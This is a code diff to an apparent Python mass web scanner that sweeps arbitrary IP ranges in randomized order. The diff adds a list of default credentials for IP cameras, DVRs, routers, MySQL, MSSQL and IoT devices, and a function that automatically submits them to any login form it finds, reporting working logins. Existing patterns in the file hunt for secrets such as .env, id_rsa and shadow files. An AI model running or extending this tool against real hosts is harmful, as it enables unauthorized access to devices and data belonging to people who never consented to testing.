@@ -13,6 +13,7 @@ import json
 from pathlib import Path
 import base64
 import os
+import random
 
 requests.packages.urllib3.disable_warnings()
 
@@ -49,17 +50,78 @@ CRITICAL_VULNS = {
 }
 
 INTERESTING_PATTERNS = {
-    'config': ['.env', 'config.php', 'config.json', 'settings.php', 'database.yml', 
+    'config': ['.env', 'config.php', 'config.json', 'settings.php', 'database.yml',
                'wp-config.php', '.htpasswd', 'web.config', 'app.config'],
-    'credentials': ['password', 'credentials', 'auth', 'users.txt', 'passwd', 
+    'credentials': ['password', 'credentials', 'auth', 'users.txt', 'passwd',
                     'shadow', 'htpasswd', 'user.txt'],
-    'upload': ['upload.php', 'uploader.php', 'fileupload', 'upload_file.php', 
+    'upload': ['upload.php', 'uploader.php', 'fileupload', 'upload_file.php',
                'file_upload.php', 'uploadfile.php'],
-    'backup': ['.sql', '.zip', '.tar.gz', '.bak', 'backup', 'dump.sql', 
+    'backup': ['.sql', '.zip', '.tar.gz', '.bak', 'backup', 'dump.sql',
                '.tar', '.rar', 'database.sql'],
-    'sensitive': ['id_rsa', '.pem', '.key', 'private', 'secret', 'privatekey', 
+    'sensitive': ['id_rsa', '.pem', '.key', 'private', 'secret', 'privatekey',
                   '.pfx', '.p12']
 }
+
+# Common default credentials for various systems
+DEFAULT_CREDENTIALS = [
+    # Generic defaults
+    {'username': 'admin', 'password': 'admin', 'description': 'Generic admin'},
+    {'username': 'admin', 'password': 'password', 'description': 'Generic admin'},
+    {'username': 'admin', 'password': '1234', 'description': 'Generic admin'},
+    {'username': 'admin', 'password': '12345', 'description': 'Generic admin'},
+    {'username': 'admin', 'password': '', 'description': 'Generic admin (no password)'},
+    {'username': 'administrator', 'password': 'administrator', 'description': 'Generic administrator'},
+    {'username': 'root', 'password': 'root', 'description': 'Generic root'},
+    {'username': 'root', 'password': 'admin', 'description': 'Generic root'},
+    {'username': 'user', 'password': 'user', 'description': 'Generic user'},
+
+    # IP Cameras
+    {'username': 'admin', 'password': '888888', 'description': 'IP Camera'},
+    {'username': 'admin', 'password': '123456', 'description': 'IP Camera'},
+    {'username': 'admin', 'password': '4321', 'description': 'IP Camera'},
+    {'username': 'admin', 'password': '1111', 'description': 'IP Camera'},
+    {'username': 'admin', 'password': '00000000', 'description': 'Hikvision'},
+    {'username': 'admin', 'password': '12345', 'description': 'Dahua/Hikvision'},
+    {'username': 'admin', 'password': 'admin123', 'description': 'Foscam'},
+    {'username': 'admin', 'password': '', 'description': 'Foscam (no password)'},
+    {'username': 'root', 'password': 'pass', 'description': 'IP Camera'},
+    {'username': 'root', 'password': '12345', 'description': 'IP Camera'},
+    {'username': 'supervisor', 'password': 'supervisor', 'description': 'IP Camera'},
+    {'username': 'ubnt', 'password': 'ubnt', 'description': 'Ubiquiti'},
+
+    # Routers and Network Devices
+    {'username': 'admin', 'password': 'admin', 'description': 'Router'},
+    {'username': 'admin', 'password': 'password', 'description': 'Router'},
+    {'username': 'admin', 'password': '1234', 'description': 'TP-Link'},
+    {'username': 'admin', 'password': '', 'description': 'D-Link (no password)'},
+    {'username': 'root', 'password': 'root', 'description': 'Router'},
+    {'username': 'admin', 'password': 'smcadmin', 'description': 'SMC Router'},
+
+    # CMS and Web Applications
+    {'username': 'admin', 'password': 'admin', 'description': 'WordPress/Joomla'},
+    {'username': 'admin', 'password': 'admin123', 'description': 'Generic CMS'},
+    {'username': 'administrator', 'password': 'administrator', 'description': 'Generic CMS'},
+    {'username': 'admin', 'password': 'changeme', 'description': 'Default changeme'},
+
+    # Database defaults
+    {'username': 'root', 'password': '', 'description': 'MySQL (no password)'},
+    {'username': 'root', 'password': 'root', 'description': 'MySQL'},
+    {'username': 'admin', 'password': 'admin', 'description': 'phpMyAdmin'},
+    {'username': 'sa', 'password': '', 'description': 'MSSQL (no password)'},
+
+    # DVR/NVR Systems
+    {'username': 'admin', 'password': '1234', 'description': 'DVR/NVR'},
+    {'username': 'admin', 'password': '12345', 'description': 'DVR/NVR'},
+    {'username': 'admin', 'password': '123456', 'description': 'DVR/NVR'},
+    {'username': 'admin', 'password': 'admin', 'description': 'DVR/NVR'},
+    {'username': '666666', 'password': '666666', 'description': 'DVR'},
+    {'username': '888888', 'password': '888888', 'description': 'DVR'},
+
+    # IoT Devices
+    {'username': 'admin', 'password': 'admin', 'description': 'IoT Device'},
+    {'username': 'pi', 'password': 'raspberry', 'description': 'Raspberry Pi'},
+    {'username': 'root', 'password': 'toor', 'description': 'IoT Device'},
+]
 
 def parse_version(version_str: str) -> Optional[tuple]:
     """Parse version string into tuple for comparison"""
@@ -76,10 +138,10 @@ def check_vulnerabilities(server_header: str) -> List[Dict[str, str]]:
     """Check server version against known vulnerabilities"""
     if not server_header:
         return []
-    
+
     server_lower = server_header.lower()
     vulnerabilities = []
-    
+
     server_type = None
     if 'apache' in server_lower:
         server_type = 'apache'
@@ -91,28 +153,28 @@ def check_vulnerabilities(server_header: str) -> List[Dict[str, str]]:
         server_type = 'lighttpd'
     elif 'tomcat' in server_lower:
         server_type = 'tomcat'
-    
+
     if not server_type or server_type not in CRITICAL_VULNS:
         return []
-    
+
     server_version = parse_version(server_header)
     if not server_version:
         return []
-    
+
     for vuln in CRITICAL_VULNS[server_type]:
         vulnerable = False
-        
+
         if 'version_range' in vuln:
             min_ver = parse_version(vuln['version_range'][0])
             max_ver = parse_version(vuln['version_range'][1])
             if min_ver and max_ver and min_ver <= server_version <= max_ver:
                 vulnerable = True
-        
+
         elif 'version' in vuln:
             exact_ver = parse_version(vuln['version'])
             if exact_ver and server_version == exact_ver:
                 vulnerable = True
-        
+
         if vulnerable:
             vulnerabilities.append({
                 'cve': vuln['cve'],
@@ -120,8 +182,118 @@ def check_vulnerabilities(server_header: str) -> List[Dict[str, str]]:
                 'description': vuln['description'],
                 'server': server_header
             })
-    
+
     return vulnerabilities
+
+def test_default_credentials(url: str, soup: BeautifulSoup) -> Optional[Dict[str, Any]]:
+    """Test default credentials on login forms"""
+    try:
+        # Find login form
+        forms = soup.find_all('form')
+        login_form = None
+
+        for form in forms:
+            # Check if form has password field
+            password_fields = form.find_all('input', {'type': 'password'})
+            if password_fields:
+                login_form = form
+                break
+
+        if not login_form:
+            return None
+
+        # Extract form action and method
+        form_action = login_form.get('action', '')
+        form_method = login_form.get('method', 'post').lower()
+        target_url = urljoin(url, form_action) if form_action else url
+
+        # Find username and password field names
+        username_field = None
+        password_field = None
+
+        # Common username field names
+        for name in ['username', 'user', 'login', 'email', 'id', 'name', 'usr']:
+            field = login_form.find('input', {'name': re.compile(name, re.I)})
+            if field and field.get('type', 'text').lower() != 'password':
+                username_field = field.get('name')
+                break
+
+        # Password field
+        pwd_field = login_form.find('input', {'type': 'password'})
+        if pwd_field:
+            password_field = pwd_field.get('name')
+
+        if not username_field or not password_field:
+            return None
+
+        # Test a few common credentials (limit to prevent lockouts)
+        session = requests.Session()
+        session.headers['User-Agent'] = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36'
+
+        # Test only the first 5 most common credentials to avoid lockouts
+        for cred in DEFAULT_CREDENTIALS[:5]:
+            try:
+                data = {
+                    username_field: cred['username'],
+                    password_field: cred['password']
+                }
+
+                # Add any hidden fields
+                hidden_fields = login_form.find_all('input', {'type': 'hidden'})
+                for field in hidden_fields:
+                    field_name = field.get('name')
+                    field_value = field.get('value', '')
+                    if field_name:
+                        data[field_name] = field_value
+
+                if form_method == 'get':
+                    response = session.get(target_url, params=data, timeout=10, verify=False, allow_redirects=False)
+                else:
+                    response = session.post(target_url, data=data, timeout=10, verify=False, allow_redirects=False)
+
+                # Check for successful login indicators
+                # 1. HTTP redirect (302, 301)
+                if response.status_code in [301, 302, 303, 307, 308]:
+                    redirect_location = response.headers.get('Location', '')
+                    # Check if redirect is not back to login page
+                    if not any(x in redirect_location.lower() for x in ['login', 'signin', 'auth', 'error']):
+                        return {
+                            'credentials_found': True,
+                            'username': cred['username'],
+                            'password': cred['password'],
+                            'credential_type': cred['description'],
+                            'login_url': target_url,
+                            'redirect_location': redirect_location
+                        }
+
+                # 2. Success in response content
+                success_indicators = ['dashboard', 'welcome', 'logout', 'successful', 'success']
+                fail_indicators = ['invalid', 'incorrect', 'failed', 'error', 'wrong']
+
+                response_text_lower = response.text.lower()
+                has_success = any(indicator in response_text_lower for indicator in success_indicators)
+                has_fail = any(indicator in response_text_lower for indicator in fail_indicators)
+
+                if has_success and not has_fail:
+                    return {
+                        'credentials_found': True,
+                        'username': cred['username'],
+                        'password': cred['password'],
+                        'credential_type': cred['description'],
+                        'login_url': target_url,
+                        'redirect_location': None
+                    }
+
+                # Small delay to avoid triggering rate limits
+                time.sleep(0.5)
+
+            except Exception as e:
+                continue
+
+        return None
+
+    except Exception as e:
+        return None
 
 class DirectoryCrawler:
     def __init__(self, base_url: str, max_depth: int = 3):
@@ -311,7 +483,9 @@ class DeepWebScanner:
             'total_scanned': 0,
             'webservers_found': 0,
             'directory_listings': 0,
-            'interesting_findings': 0
+            'interesting_findings': 0,
+            'current_ip_range': None,
+            'current_ip': None
         }
         self.ports = ports or [80, 443, 3000, 3128, 5000, 8080, 8081, 8443, 4434]
         self.callback = callback
@@ -393,6 +567,8 @@ class DeepWebScanner:
             
             vulns = check_vulnerabilities(server)
             
+            has_login = len(soup.find_all(attrs={'type': 'password'})) > 0
+
             result = {
                 'url': url,
                 'ip': ip,
@@ -400,17 +576,27 @@ class DeepWebScanner:
                 'title': title_text,
                 'server': server,
                 'content_size': len(response.content),
-                'has_login': len(soup.find_all(attrs={'type': 'password'})) > 0,
+                'has_login': has_login,
                 'timestamp': datetime.now().isoformat(),
                 'is_directory_listing': False,
                 'status_code': response.status_code,
                 'vulnerabilities': vulns
             }
-            
+
             if vulns:
                 print(f"[VULN] {url} - {server}")
                 for v in vulns:
                     print(f"       [{v['severity']}] {v['cve']}: {v['description']}")
+
+            # Test default credentials if login form is present
+            if has_login:
+                print(f"[LOGIN] Testing default credentials on {url}...")
+                cred_result = test_default_credentials(url, soup)
+                if cred_result:
+                    result['default_credentials'] = cred_result
+                    print(f"[CREDS FOUND] {url} - {cred_result['username']}:{cred_result['password']} ({cred_result['credential_type']})")
+                    if cred_result.get('redirect_location'):
+                        print(f"              Redirects to: {cred_result['redirect_location']}")
             
             if is_dir_listing:
                 result['is_directory_listing'] = True
@@ -448,9 +634,14 @@ class DeepWebScanner:
     def scan_ip_range(self, ip_range: str, max_workers: int = 100):
         if not self.running:
             return
-        
+
         print(f"[SCAN] Starting scan of {ip_range}")
-            
+
+        # Update current IP range being scanned
+        self.stats['current_ip_range'] = ip_range
+        if self.callback:
+            self.callback({'type': 'stats', 'data': self.stats})
+
         if '-' in ip_range:
             start_ip, end_ip = ip_range.split('-')
             start = ipaddress.IPv4Address(start_ip.strip())
@@ -479,10 +670,12 @@ class DeepWebScanner:
             ip, port = target
             if not self.running:
                 return None
-                
+
             self.stats['total_scanned'] += 1
-            
-            if self.stats['total_scanned'] <= 100 or self.stats['total_scanned'] % 50 == 0:
+            self.stats['current_ip'] = ip
+
+            # Send updates less frequently: first 100 checks, then every 100 checks
+            if self.stats['total_scanned'] <= 100 or self.stats['total_scanned'] % 100 == 0:
                 if self.callback:
                     self.callback({'type': 'stats', 'data': self.stats})
             
@@ -511,14 +704,17 @@ class DeepWebScanner:
     
     def scan_from_file(self, input_file: str, max_workers: int = 100):
         print(f"[FILE] Reading IP ranges from {input_file}")
-        
+
         try:
             with open(input_file, 'r') as f:
                 lines = f.readlines()
-            
+
             valid_lines = [l.strip() for l in lines if l.strip() and not l.strip().startswith('#')]
-            print(f"[INFO] Found {len(valid_lines)} IP ranges to scan")
-            
+
+            # Randomize the order of IP ranges
+            random.shuffle(valid_lines)
+            print(f"[INFO] Found {len(valid_lines)} IP ranges to scan (randomized order)")
+
             for idx, line in enumerate(valid_lines, 1):
                 if not self.running:
                     break
